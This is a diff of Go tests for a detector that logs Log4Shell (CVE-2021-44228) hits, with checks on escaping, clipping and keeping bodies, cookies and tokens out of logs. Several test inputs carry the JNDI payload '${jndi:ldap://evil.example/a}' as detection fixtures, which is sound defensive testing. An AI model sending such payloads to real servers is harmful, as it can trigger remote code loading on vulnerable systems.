@@ -28,11 +28,12 @@ func TestCVEHitLog4ShellLogAndEvent(t *testing.T) {
 		t.Fatalf("want exactly one http cve hit line, got %d in %q", len(cveLines), out)
 	}
 	line := cveLines[0]
-	if !strings.Contains(line, "http cve hit rule=log4shell rev=1") {
-		t.Fatalf("log4shell rule/rev missing: %q", line)
+	want := `http cve hit cve=CVE-2021-44228 rule=log4shell rev=1 kind=exploit confidence=high rules=1 ip=203.0.113.80 method="GET" path="/" query="" ua="${jndi:ldap://evil.example/a}"`
+	if line != want {
+		t.Fatalf("log line\n got %q\nwant %q", line, want)
 	}
-	if !strings.Contains(line, `ua="${jndi:ldap://evil.example/a}"`) {
-		t.Fatalf("UA not %%q-escaped in log: %q", line)
+	if cvematch.BaseRulesVersion() != "1" {
+		t.Fatalf("example assumes rules=1, BaseRulesVersion=%q", cvematch.BaseRulesVersion())
 	}
 
 	hits, ok := got.Raw["cve_hits"].([]map[string]any)
@@ -80,16 +81,17 @@ func TestCVEHitLogEscapesControlCharsAndClips(t *testing.T) {
 
 	long := strings.Repeat("Z", cveLogClipPath+80)
 	ua := "ua\n\r\x00\x1b" + strings.Repeat("U", cveLogClipUA+80)
-	body := "body\n\r\x00\x1b${jndi:ldap://x/a}" + strings.Repeat("B", cveLogClipBody+80)
+	// httptest.NewRequest rejects a method that contains CTL. Assign Method
+	// afterwards; net/http stores it as a plain string, so \n \r \x00 \x1b
+	// are allowed on the value the handler logs.
+	method := "M\n\r\x00\x1b" + strings.Repeat("M", cveLogClipMethod+40)
 
-	// Build URL without raw controls (NewRequest parses the target); then
-	// overwrite Path/RawQuery with hostile values as a real attacker socket would.
-	req := httptest.NewRequest(http.MethodPost, "/x", strings.NewReader(body))
-	req.URL.Path = "/p\n\r\x00\x1b" + long
+	req := httptest.NewRequest(http.MethodGet, "/x", nil)
+	req.Method = method
+	// ${jndi:...} is what makes log4shell hit; controls and the Z-run sit after it.
+	req.URL.Path = "/${jndi:ldap://x/a}\n\r\x00\x1b" + long
 	req.URL.RawQuery = "q=a\nb\rc\x00d\x1b" + long
-	req.Header.Set("Content-Type", "text/plain")
 	req.Header.Set("User-Agent", ua)
-	req.Header.Set("X-Evil", "h\n\r\x00\x1b"+strings.Repeat("H", cveLogClipHeaders+80))
 	req.RemoteAddr = "203.0.113.81:4401"
 	s.handle(httptest.NewRecorder(), req)
 
@@ -110,22 +112,56 @@ func TestCVEHitLogEscapesControlCharsAndClips(t *testing.T) {
 			!strings.Contains(line, `\x00`) && !strings.Contains(line, `\x1b`) {
 			t.Fatalf("expected escaped controls in %%q fields: %q", line)
 		}
+		methodQ := quotedField(line, "method=")
 		pathQ := quotedField(line, "path=")
+		queryQ := quotedField(line, "query=")
 		uaQ := quotedField(line, "ua=")
-		bodyQ := quotedField(line, "body=")
-		if pathQ == "" || uaQ == "" || bodyQ == "" {
+		if methodQ == "" || pathQ == "" || queryQ == "" || uaQ == "" {
 			t.Fatalf("missing quoted fields: %q", line)
 		}
-		// Clip is on the raw value before %q; escaped form must not embed the
-		// unclipped marker runs used in this test.
+		for _, q := range []string{methodQ, pathQ, queryQ, uaQ} {
+			if !strings.Contains(q, `\n`) || !strings.Contains(q, `\r`) ||
+				!strings.Contains(q, `\x00`) || !strings.Contains(q, `\x1b`) {
+				t.Fatalf("field missing escaped controls: %q in %q", q, line)
+			}
+		}
+		// Clip is on the raw value before %q.
 		if strings.Count(pathQ, "Z") > cveLogClipPath {
 			t.Fatalf("path not clipped to %d: %q", cveLogClipPath, pathQ)
+		}
+		if strings.Count(queryQ, "Z") > cveLogClipQuery {
+			t.Fatalf("query not clipped to %d: %q", cveLogClipQuery, queryQ)
 		}
 		if strings.Count(uaQ, "U") > cveLogClipUA {
 			t.Fatalf("ua not clipped to %d: %q", cveLogClipUA, uaQ)
 		}
-		if strings.Count(bodyQ, "B") > cveLogClipBody {
-			t.Fatalf("body not clipped to %d: %q", cveLogClipBody, bodyQ)
+		if strings.Count(methodQ, "M") > cveLogClipMethod {
+			t.Fatalf("method not clipped to %d: %q", cveLogClipMethod, methodQ)
+		}
+	}
+}
+
+func TestCVEHitLogOmitsBodyAndHeaders(t *testing.T) {
+	buf := captureLog(t)
+	s := &Server{Report: func(queue.Event) {}}
+	const marker = "BODYMARKER-secret-XYZ"
+	body := marker + " ${jndi:ldap://x/a}"
+	req := httptest.NewRequest(http.MethodPost, "/api", strings.NewReader(body))
+	req.Header.Set("Content-Type", "text/plain")
+	req.Header.Set("Cookie", "secret=XYZ")
+	req.Header.Set("Authorization", "Bearer super-secret-token")
+	req.RemoteAddr = "203.0.113.83:4403"
+	s.handle(httptest.NewRecorder(), req)
+	out := buf.String()
+	cveLines := cveHitLines(out)
+	if len(cveLines) < 1 {
+		t.Fatalf("expected a cve hit from the body payload, log=%q", out)
+	}
+	for _, line := range cveLines {
+		if strings.Contains(line, marker) || strings.Contains(line, "secret=XYZ") ||
+			strings.Contains(line, "super-secret-token") || strings.Contains(line, "Cookie") ||
+			strings.Contains(line, "body=") || strings.Contains(line, "headers=") {
+			t.Fatalf("body or header leaked into cve log: %q", line)
 		}
 	}
 }
